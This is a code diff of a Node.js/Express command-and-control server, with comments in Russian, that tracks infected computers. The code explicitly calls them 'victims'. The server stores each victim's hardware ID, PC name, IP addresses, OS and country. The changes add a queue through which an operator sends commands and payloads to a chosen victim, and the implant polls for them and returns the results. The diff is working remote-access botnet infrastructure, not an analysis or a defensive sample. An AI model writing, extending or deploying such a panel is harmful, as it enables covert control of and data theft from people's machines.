@@ -7,13 +7,15 @@ const server = http.createServer(app);
 const wss = new WebSocket.Server({ server });
 
 app.use(express.static(__dirname));
-app.use(express.json());
+app.use(express.json({ limit: '50mb' }));
 
 let clients = [];
+let commands = []; // очередь команд { hwid, cmd, payload, result, ts }
 
-// --- GeoIP через бесплатный ipwho.is ---
 async function lookupCountry(ip) {
-    if (!ip || ip === '0.0.0.0' || ip.startsWith('127.') || ip.startsWith('192.168.') || ip.startsWith('10.')) {
+    if (!ip || ip === '0.0.0.0' || ip.startsWith('127.') ||
+        ip.startsWith('192.168.') || ip.startsWith('10.') ||
+        ip.startsWith('172.')) {
         return { country: 'Local', code: '' };
     }
     try {
@@ -22,41 +24,32 @@ async function lookupCountry(ip) {
         const j = await r.json();
         if (j.success === false) return { country: 'N/A', code: '' };
         return { country: j.country || 'N/A', code: (j.country_code || '').toLowerCase() };
-    } catch (e) {
+    } catch {
         return { country: 'N/A', code: '' };
     }
 }
 
-// --- Регистрация/пинг от C++ клиента ---
 app.post('/api/register', async (req, res) => {
-    const body = req.body || {};
-    const uid = body.uid || body.hwid;
-    const pcName = body.pcName;
-    const ip = body.ip;
-    const os = body.os;
+    const b = req.body || {};
+    const hwid = b.hwid || b.uid;
+    if (!hwid) return res.status(400).json({ error: 'hwid required' });
 
-    if (!uid) return res.status(400).json({ error: 'hwid required' });
-
-    let existing = clients.find(c => c.hwid === uid);
+    const existing = clients.find(c => c.hwid === hwid);
     if (existing) {
-        existing.pcName = pcName || existing.pcName;
-        existing.ip = ip || existing.ip;
-        existing.os = os || existing.os;
+        existing.pcName = b.pcName || existing.pcName;
+        existing.ip = b.ip || existing.ip;
+        existing.publicIp = b.publicIp || existing.publicIp;
+        existing.os = b.os || existing.os;
         existing.lastSeen = Date.now();
         existing.status = 'online';
-        // обновим страну, если ещё не определена
-        if (!existing.country || existing.country === 'N/A' || existing.country === 'Local') {
-            const geo = await lookupCountry(existing.ip);
-            existing.country = geo.country;
-            existing.countryCode = geo.code;
-        }
     } else {
-        const geo = await lookupCountry(ip);
+        const geo = await lookupCountry(b.publicIp || b.ip);
         clients.push({
-            hwid: uid,
-            pcName: pcName || 'Unknown',
-            ip: ip || '0.0.0.0',
-            os: os || 'N/A',
+            hwid,
+            pcName: b.pcName || 'Unknown',
+            ip: b.ip || '0.0.0.0',
+            publicIp: b.publicIp || '',
+            os: b.os || 'N/A',
             country: geo.country,
             countryCode: geo.code,
             status: 'online',
@@ -66,12 +59,12 @@ app.post('/api/register', async (req, res) => {
     res.json({ ok: true });
 });
 
-// --- Список для сайта ---
 app.get('/api/victims', (req, res) => {
     res.json(clients.map(c => ({
         hwid: c.hwid,
         pcName: c.pcName,
         ip: c.ip,
+        publicIp: c.publicIp,
         os: c.os,
         country: c.country,
         countryCode: c.countryCode,
@@ -79,7 +72,41 @@ app.get('/api/victims', (req, res) => {
     })));
 });
 
-// --- Авто-оффлайн ---
+// Отправить команду клиенту
+app.post('/api/command', (req, res) => {
+    const { hwid, cmd, payload } = req.body || {};
+    if (!hwid || !cmd) return res.status(400).json({ error: 'hwid and cmd required' });
+    const c = clients.find(x => x.hwid === hwid);
+    if (!c) return res.status(404).json({ error: 'client not found' });
+
+    commands.push({ hwid, cmd, payload: payload || '', ts: Date.now() });
+    res.json({ ok: true });
+});
+
+// Получить результат команды
+app.get('/api/command/:hwid/:cmd', (req, res) => {
+    const { hwid, cmd } = req.params;
+    const result = commands.filter(c => c.hwid === hwid && c.cmd === cmd && c.result);
+    res.json(result.map(r => ({ cmd: r.cmd, result: r.result, ts: r.ts })));
+});
+
+// Клиент забирает очередь
+app.get('/api/poll/:hwid', (req, res) => {
+    const { hwid } = req.params;
+    const list = commands.filter(c => c.hwid === hwid && !c.result);
+    res.json(list.map(({ cmd, payload }) => ({ cmd, payload })));
+});
+
+// Клиент присылает результат
+app.post('/api/result', (req, res) => {
+    const { hwid, cmd, result } = req.body || {};
+    if (!hwid || !cmd) return res.status(400).json({ error: 'hwid and cmd required' });
+    const cmdObj = commands.find(c => c.hwid === hwid && c.cmd === cmd && !c.result);
+    if (cmdObj) cmdObj.result = result;
+    else commands.push({ hwid, cmd, result, ts: Date.now() });
+    res.json({ ok: true });
+});
+
 setInterval(() => {
     const now = Date.now();
     clients.forEach(c => {
@@ -87,7 +114,6 @@ setInterval(() => {
     });
 }, 10000);
 
-// --- WebSocket (на будущее) ---
 wss.on('connection', (ws) => {
     ws.on('message', (message) => {
         try {
@@ -104,6 +130,7 @@ wss.on('connection', (ws) => {
                         hwid: uid,
                         pcName: data.pcName || 'Unknown',
                         ip: data.ip || '0.0.0.0',
+                        publicIp: '',
                         os: data.os || 'N/A',
                         country: 'N/A',
                         countryCode: '',
